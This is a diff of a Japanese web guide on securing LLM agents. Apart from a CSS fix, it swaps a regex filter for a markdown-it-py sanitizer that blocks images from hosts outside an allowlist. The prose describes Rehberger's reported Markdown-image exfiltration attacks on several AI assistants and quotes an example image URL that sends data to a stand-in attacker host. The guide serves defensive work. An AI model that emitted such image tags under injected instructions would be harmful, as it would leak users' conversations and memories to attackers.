@@ -76,8 +76,8 @@ a{color:var(--ac)}
 em{color:var(--tx2)}
 #menu,#bd{display:none}
 @media(max-width:1024px){
-.sidebar{transform:translateX(-100%);box-shadow:none}
-.sidebar.open{transform:none}
+.sidebar{transform:translateX(-100%);visibility:hidden;box-shadow:none;transition:transform .25s,visibility .25s}
+.sidebar.open{transform:none;visibility:visible}
 main{margin-left:0;padding:28px 18px 120px}
 .hero{padding:20px}
 #menu{display:flex;position:fixed;right:18px;bottom:18px;z-index:60;width:54px;height:54px;border-radius:50%;border:1px solid var(--ac);background:var(--bg4);color:var(--ac);font-size:1.5rem;align-items:center;justify-content:center;cursor:pointer}
@@ -747,19 +747,36 @@ def execute_tool(call, user, approve_fn):
 </table></div>
 <p><strong>実例：Markdown画像による持ち出し（Johann Rehberger の継続的な報告）</strong></p>
 <p>Embrace The Red の Johann Rehberger は、LLMが出力する Markdown の画像タグ（<code>![x](https://攻撃者.example/log?data=…)</code>）を、<strong>ブラウザが自動で取得してしまう</strong>ことで、会話履歴や記憶が攻撃者のサーバーへ送られる手口を、複数の主要アシスタントで繰り返し示しました。2025年8月の「Month of AI Bugs」では、ChatGPT・Codex・Cursor・Devin・Claude Code・GitHub Copilot・Google Jules など多数の製品で、ゼロクリックの持ち出し、任意コード実行、長期記憶への永続化といった問題が公開されています（Cursor の Mermaid 経由の持ち出しは CVE-2025-54132）。</p>
-<div class="cb"><div class="cbh"><span>python</span><button class="cp">コピー</button></div><pre><code class="language-python"># 例：LLM出力のMarkdownから、許可ドメイン以外の画像・リンクを除去する簡易フィルタ
-import re
+<div class="cb"><div class="cbh"><span>python</span><button class="cp">コピー</button></div><pre><code class="language-python"># 例：Markdownをパースして参照リンク解決後の画像URLを検証するフィルタ（markdown-it-py）
+# 注意：ブラウザ側での画像リクエスト制御には、これとは別に CSP（img-src）も併用する
 from urllib.parse import urlparse
+from markdown_it import MarkdownIt
 
 ALLOWED_IMAGE_HOSTS = {&quot;cdn.example.com&quot;, &quot;charts.example.com&quot;}  # 列挙可能な少数のホストだけ許可
+md = MarkdownIt(&quot;commonmark&quot;, {&quot;html&quot;: False})  # 生HTML（&lt;img ...&gt; 等）を無効化しエスケープ出力する
 
-MD_IMAGE = re.compile(r&quot;!\[[^\]]*\]\((?P&lt;url&gt;[^)\s]+)[^)]*\)&quot;)
+def is_allowed_image_url(url: str) -&gt; bool:
+    try:
+        parsed = urlparse(url)
+    except ValueError:
+        return False
+    return parsed.scheme == &quot;https&quot; and (parsed.hostname or &quot;&quot;) in ALLOWED_IMAGE_HOSTS
 
-def strip_untrusted_images(markdown: str) -&gt; str:
-    def repl(m):
-        host = urlparse(m.group(&quot;url&quot;)).hostname or &quot;&quot;
-        return m.group(0) if host in ALLOWED_IMAGE_HOSTS else &quot;[画像は無効化されました]&quot;
-    return MD_IMAGE.sub(repl, markdown)
+def sanitize_markdown_images(markdown: str) -&gt; str:
+    tokens = md.parse(markdown)  # 参照スタイル（![x][ref]）も解決されたトークン木を得る
+    for token in tokens:
+        if token.type != &quot;inline&quot; or not token.children:
+            continue
+        for child in token.children:
+            if child.type == &quot;image&quot;:
+                src = child.attrGet(&quot;src&quot;) or &quot;&quot;
+                if not is_allowed_image_url(src):
+                    child.type = &quot;text&quot;
+                    child.tag = &quot;&quot;
+                    child.attrs = None
+                    child.children = None
+                    child.content = &quot;[画像は無効化されました]&quot;
+    return md.renderer.render(tokens, md.options, {})
 </code></pre></div>
 <div class="callout"><p><strong>補足</strong>：許可リストの落とし穴にも注意が必要です。Rehberger の報告では、許可ドメイン配下の「誰でもログ付きで作れるストレージ」（例：クラウドの公開バケット）が持ち出し経路として悪用されました。<strong>許可ホストは「自社が完全に管理できるもの」に限定</strong>します。</p></div>
 <p><strong>ポイント</strong>：エグレス（外向き通信）を<strong>検知・制御の中心</strong>に据えます。攻撃文の言い換えは無数にありますが、エージェントが通信してよい相手は<strong>数えられるほど</strong>しかないからです。</p>
